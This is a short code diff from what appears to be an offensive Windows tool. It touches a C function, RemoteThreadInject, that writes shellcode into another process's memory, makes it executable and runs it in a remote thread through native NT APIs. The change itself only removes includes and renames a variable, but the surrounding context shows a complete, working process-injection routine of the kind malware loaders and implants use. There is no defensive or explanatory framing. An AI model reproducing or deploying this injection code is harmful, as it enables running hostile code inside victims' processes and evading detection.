@@ -1,7 +1,5 @@
 #include "Inject.h"
 #include "Globals.h"
-#include "Common.h"
-#include "Memory.h"
 
 bool RemoteThreadInject(DWORD pid, ShellCode* sc) {
     if (!pid || !sc || !sc->len) {
@@ -19,8 +17,8 @@ bool RemoteThreadInject(DWORD pid, ShellCode* sc) {
         SIZE_T RegionSize = sc->len;
         if (NT_SUCCESS(API.NtAllocateVirtualMemory(hProcess, &RegionAddress, 0, &RegionSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE))) {
             if (NT_SUCCESS(API.NtWriteVirtualMemory(hProcess, RegionAddress, sc->code, sc->len, NULL))) {
-                ULONG old_protect = 0;
-                if (NT_SUCCESS(API.NtProtectVirtualMemory(hProcess, &RegionAddress, &RegionSize, PAGE_EXECUTE_READ, &old_protect))) {
+                ULONG OldProtect = 0;
+                if (NT_SUCCESS(API.NtProtectVirtualMemory(hProcess, &RegionAddress, &RegionSize, PAGE_EXECUTE_READ, &OldProtect))) {
                     HANDLE hThread = NULL;
                     if (NT_SUCCESS(API.NtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL, hProcess, RegionAddress, NULL, 0, 0, 0, 0, NULL))) {
                         return true;
